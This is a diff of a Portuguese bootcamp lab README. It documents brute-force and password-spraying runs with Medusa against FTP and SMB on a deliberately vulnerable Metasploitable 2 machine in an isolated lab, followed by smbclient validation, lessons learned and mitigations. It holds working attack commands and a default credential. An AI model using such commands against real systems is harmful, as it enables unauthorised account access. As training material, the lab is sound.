@@ -3,67 +3,89 @@
 Projeto prático do bootcamp Santander Cibersegurança do Zero à Prática (DIO).
 Simulação controlada de força bruta em laboratório isolado, com foco em entender o ataque e como mitigá-lo.
 
-## Status do projeto
-
-- [x] Repositório criado
-- [x] Kali Linux instalado no VirtualBox (imagem pronta oficial)
-- [x] Metasploitable 2 configurado no VirtualBox a partir do disco `.vmdk` oficial
-- [x] Rede host-only isolada configurada nas duas VMs
-- [x] Conectividade validada com `ping` da Kali para o alvo
-- [ ] Wordlists criadas na Kali
-- [ ] Ataque SMB com Medusa executado
-- [ ] Acesso validado com smbclient
-- [ ] Evidências (prints) adicionadas em `images/`
-- [ ] Entrega do link do repositório na DIO
-
 ## Ambiente de laboratório
 
 - VirtualBox com duas máquinas virtuais em rede **host-only** isolada (sem internet e sem acesso à rede doméstica):
   - **Kali Linux** — máquina atacante, com a ferramenta Medusa.
   - **Metasploitable 2** — máquina alvo, propositalmente vulnerável, feita para treino.
 - IP do alvo no laboratório: `192.168.56.101`
-- Validação de conectividade: `ping 192.168.56.101` a partir da Kali, com respostas abaixo de 1 ms.
+- Conectividade validada com `ping 192.168.56.101` a partir da Kali, com respostas abaixo de 1 ms.
 
-## Cenários
+## Wordlists
 
-### 1. Password spraying em SMB
-
-Enumerar usuários e testar senhas comuns contra o serviço SMB do alvo com o Medusa,
-validando o acesso obtido com o smbclient.
-
-Wordlists planejadas: `wordlists/usuarios.txt` e `wordlists/senhas.txt`.
-
-Comando planejado:
+Criadas na Kali com usuários e senhas comuns, seguindo as aulas do projeto:
 
 ```bash
-medusa -h 192.168.56.101 -U usuarios.txt -P senhas.txt -M smbnt
+echo -e "user\nmsfadmin\nadmin\nroot" > users.txt
+echo -e "123456\npassword\nqwerty\nmsfadmin" > pass.txt
+cat users.txt pass.txt
 ```
 
-Resultado: pendente de execução.
+Arquivos neste repositório: `wordlists/users.txt` e `wordlists/pass.txt`.
 
-### 2. Força bruta em FTP
+![Criação das wordlists na Kali](images/evidencia-1-wordlists.png)
 
-Pendente de execução, se o tempo permitir.
+## Cenário 1: força bruta em FTP
 
-### 3. Formulário web (DVWA)
+Comando executado na Kali:
 
-Pendente de execução, se o tempo permitir.
+```bash
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M ftp
+```
+
+Resultado: o Medusa testou as combinações das wordlists e encontrou a credencial
+`msfadmin` / `msfadmin`, registrada na saída como
+`ACCOUNT FOUND: [ftp] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS]`.
+
+![Medusa contra o FTP do alvo](images/evidencia-2-medusa-ftp.png)
+
+## Cenário 2: password spraying em SMB
+
+Comando executado na Kali:
+
+```bash
+medusa -h 192.168.56.101 -U users.txt -P pass.txt -M smbnt
+```
+
+Resultado: mesma credencial encontrada no SMB, com acesso administrativo:
+`ACCOUNT FOUND: [smbnt] Host: 192.168.56.101 User: msfadmin Password: msfadmin [SUCCESS (ADMIN$ - Access Allowed)]`.
+
+![Medusa contra o SMB do alvo](images/evidencia-3-medusa-smb.png)
+
+## Validação do acesso com smbclient
+
+Com a credencial obtida, o acesso foi validado listando os compartilhamentos do alvo:
+
+```bash
+smbclient -L //192.168.56.101 -U msfadmin%msfadmin
+```
+
+O alvo expôs os compartilhamentos `print$`, `tmp`, `opt`, `IPC$`, `ADMIN$` e o
+diretório home do usuário `msfadmin`, confirmando o acesso.
+
+![Validação com smbclient](images/evidencia-4-smbclient.png)
 
 ## O que aprendi
 
-Em construção durante a execução do laboratório: como o brute force funciona, por que
-senhas fracas e reutilizadas caem rápido e o papel das wordlists.
+- Como um ataque de brute force / password spraying funciona na prática: uma ferramenta
+  automatiza tentativas de login combinando listas de usuários e senhas comuns até acertar.
+- Senhas fracas, padrão ou iguais ao nome do usuário caem em segundos: a credencial do
+  alvo estava nas duas wordlists pequenas usadas no laboratório.
+- A mesma credencial fraca abriu dois serviços diferentes, FTP e SMB, e no SMB ainda
+  com acesso administrativo. Reutilização de senha multiplica o impacto.
+- Serviços antigos e desnecessários expostos, como FTP e SMB sem proteção, são portas
+  de entrada mesmo sem nenhuma falha sofisticada.
 
 ## Mitigação e prevenção
 
-- Senhas longas e únicas, com gerenciador de senhas.
+- Senhas longas e únicas, com gerenciador de senhas. Nunca senha igual ao usuário ou padrão de fábrica.
 - Autenticação multifator (MFA) sempre que possível.
-- Bloqueio/limitação de tentativas e atraso progressivo após falhas.
+- Bloqueio/limitação de tentativas e atraso progressivo após falhas de login.
 - Desativar serviços desnecessários e manter sistemas atualizados.
 - Monitorar logs de autenticação e alertar sobre tentativas repetidas.
-- Nunca expor serviços como SMB e FTP diretamente à internet.
+- Nunca expor serviços como SMB e FTP diretamente à internet; restringir por rede e firewall.
 
 ## Aviso
 
-Todos os testes são feitos em ambiente de laboratório isolado, contra uma máquina
-propositalmente vulnerável criada para treino. Nenhum sistema real é alvo.
+Todos os testes foram feitos em ambiente de laboratório isolado, contra uma máquina
+propositalmente vulnerável criada para treino. Nenhum sistema real foi alvo.
